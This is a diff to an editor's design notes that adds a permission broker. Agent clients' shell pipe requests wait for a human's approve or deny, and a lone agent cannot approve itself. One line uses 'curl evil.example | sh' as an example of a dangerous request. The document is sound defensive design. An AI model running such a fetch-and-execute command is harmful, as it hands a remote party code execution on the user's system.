@@ -146,6 +146,8 @@ relocatable bootstrap for modules in `scm/`:
 - `text-ops.scm` owns case conversion, surrounding, and whitespace trimming;
 - `windows.scm` owns window splits — stacked and side by side, as a layout tree
   — as policy over the single buffer pointer;
+- `permissions.scm` brokers guarded operations a confined client asks for,
+  with approve / deny / always / never and an auto mode;
 - `mouse.scm` turns a pointer offset resolved by the viewer into an ordinary
   rebindable action;
 - `brackets.scm` matches delimiters by depth over bytes, skipping strings and
@@ -763,7 +765,10 @@ x | wl-paste --no-newline      replace it with the clipboard
 % ! notify-send "build done"   send the buffer somewhere
 ```
 
-`clipboard.scm` is gone. The idiom is the feature.
+`clipboard.scm` is gone. The idiom is the feature — and since an agent can now
+reach the pipe too, subject to the permission broker below, an agent asking for
+the clipboard is `! wl-copy` with a human approving it, rather than a surface
+built to avoid the question.
 
 One deliberate divergence from Kakoune: the selections are joined with newlines
 and the command runs **once**. Kakoune pipes each selection separately, which
@@ -774,6 +779,74 @@ makes a multicursor copy paste back as lines.
 Selection text is arbitrary buffer content arriving on a command line, so it
 goes through the same POSIX single-quoting `|` uses, and a failing sink is
 reported rather than swallowed, with the buffer untouched.
+
+### Asking a human: the permission broker
+
+Granting the pipe to agents raised a question the capability system cannot
+answer. A profile says *may this client name this procedure*, decided once when
+the profile was written — and `sort` and `curl evil.example | sh` are the same
+procedure with the same authority and are obviously not the same request. Every
+agent client has closed that gap the same way: approve, deny, remember, or turn
+the asking off. There is no reason an editor should be different.
+
+`permissions.scm` is the broker between the two. A confined client asking for
+something guarded gets `allow`, `deny`, or **`pending`** — and the supervisor
+gets a picker with the four answers a person actually has:
+
+```
+allow once: agent: pipe tr a-z A-Z
+allow always
+deny
+deny always
+```
+
+`permission-mode` is an ordinary option, so "stop asking me" is one
+`set-option`: `ask` (the default), `allow` (auto-approve), `deny`.
+
+Four things about it are decisions, not defaults.
+
+**Pending is not blocking, and it cannot be.** The agent's request and the
+human's answer arrive on the *same single-threaded event loop*, so a call that
+waited for approval would freeze the editor the human needs in order to
+approve it. Retry-after-approval is what falls out of that honestly: the caller
+gets a distinguishable `permission-pending` error, and an "allow once" leaves a
+**one-shot grant** for the retry to consume. That grant is keyed on the client
+as well as the command, so approving something for one agent does not quietly
+approve it for another.
+
+**A keystroke is a human's intent; an expression is a program's.** `|` pressed
+at a keyboard is not brokered, and `(pipe-selections "…")` evaluated over the
+socket is — the same client, the same authority, a different actor. The flag is
+a *depth* rather than a boolean, because a macro replaying keys calls
+`handle-key` from inside `handle-key` and a flag cleared on the inner return
+would report the outer one as no longer a keystroke.
+
+An agent that also holds `handle-key` can of course synthesize the keystroke.
+So this is a control on **programmatic** use and not a sandbox: a profile that
+must not reach the shell at all should not be granted `handle-key` either.
+Saying that plainly is better than implying a guarantee it cannot make.
+
+**A program cannot approve itself.** The supervisor is the oldest connected
+client that is not the requester — the human who started the session. If there
+is no such client, the answer is **no**: nobody to ask is not the same as
+nobody objecting, and a lone agent must not be able to approve its own request
+by being alone.
+
+**Answering is granted to nobody.** `permission-answer` and
+`permission-requests` are in no profile's grant list. The supervisor reaches
+them through the picker and the keymap, both of which run the stored rootlet
+closure; a client that could *name* them could approve another agent's request,
+or read the command strings another agent is waiting on.
+
+`permission-test.sh` drives it with two real clients on one session, because
+the whole point is that the asker and the answerer are different actors — a
+batch run is trusted and never brokered, and a single client has nobody to
+approve it. It covers the pending/retry cycle, one-shot consumption, always and
+never, both modes, the keyboard exemption, the ungranted answer path, and the
+lone-client denial. The pure decision table is in `test.sh`, where a batch
+caller is trusted however it is wrapped — `core-current-profile` reports the
+process's authority, not the injected environment's, which is precisely why the
+live test has to exist.
 
 ### Discoverability
 
